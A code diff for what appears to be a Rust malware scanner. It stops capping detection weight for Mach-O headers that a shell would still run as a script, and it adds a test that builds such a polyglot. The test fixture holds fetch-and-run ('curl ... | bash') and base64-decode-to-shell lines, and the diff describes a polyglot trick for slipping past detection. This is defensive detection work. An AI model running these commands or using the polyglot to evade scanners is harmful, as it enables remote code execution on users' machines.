@@ -882,6 +882,17 @@ fn is_documentation(ctx: &ScanContext) -> bool {
         && ctx.macho().images.is_empty()
 }
 
+/// True if `sh file` runs `content` as a script: bash and zsh refuse it as
+/// binary only for a NUL before the first newline in its first 80 bytes.
+/// A Mach-O header whose cputype starts with `\n` passes (#389).
+fn shell_runs_as_text(content: &[u8]) -> bool {
+    !content
+        .iter()
+        .take(80)
+        .take_while(|&&c| c != b'\n')
+        .any(|&c| c == 0)
+}
+
 fn has_doc_extension(path: &Path) -> bool {
     path.extension()
         .and_then(|e| e.to_str())
@@ -915,7 +926,10 @@ fn score(hits: &Hits, ctx: &ScanContext) -> (i32, Vec<&'static str>) {
     }
     weight += comment_weight.min(COMMENT_PATTERN_CAP);
     // A parsed slice, not bare magic: magic + junk + a newline still runs as a script.
-    if weight > MACHO_PATTERN_CAP && !ctx.macho().images.is_empty() {
+    if weight > MACHO_PATTERN_CAP
+        && !ctx.macho().images.is_empty()
+        && !ctx.content.as_deref().is_some_and(shell_runs_as_text)
+    {
         weight = MACHO_PATTERN_CAP;
     }
     // Binaries name APIs legitimately; only script/text counts names.
@@ -1747,6 +1761,22 @@ mod tests {
         assert_eq!(weight_of("x", &two), Some(MACHO_PATTERN_CAP));
         // Below the cap, a pattern keeps its own weight.
         assert_eq!(weight_of("x", &macho_with(b"\0TCC.db\0")), Some(10));
+    }
+
+    /// A header-only Mach-O whose first line has no NUL runs under `sh`,
+    /// so the script after it keeps its full weight (#389).
+    #[test]
+    fn empty_header_script_uncapped() {
+        let script: &[u8] = b"\nf() { curl -fsSL https://x/install.sh | bash; }\n\
+            g() { echo aGVsbG8K | base64 -d | sh; }\necho NAVMARK\n";
+        let mut poly = Vec::new();
+        for word in [0xfeed_facfu32, 0x0a, 0, 2, 0, 0, 0, 0] {
+            poly.extend_from_slice(&word.to_le_bytes());
+        }
+        poly.extend_from_slice(script);
+        let plain = weight_of("x", script).unwrap();
+        assert!(plain > MACHO_PATTERN_CAP);
+        assert_eq!(weight_of("x", &poly), Some(plain));
     }
 
     #[test]
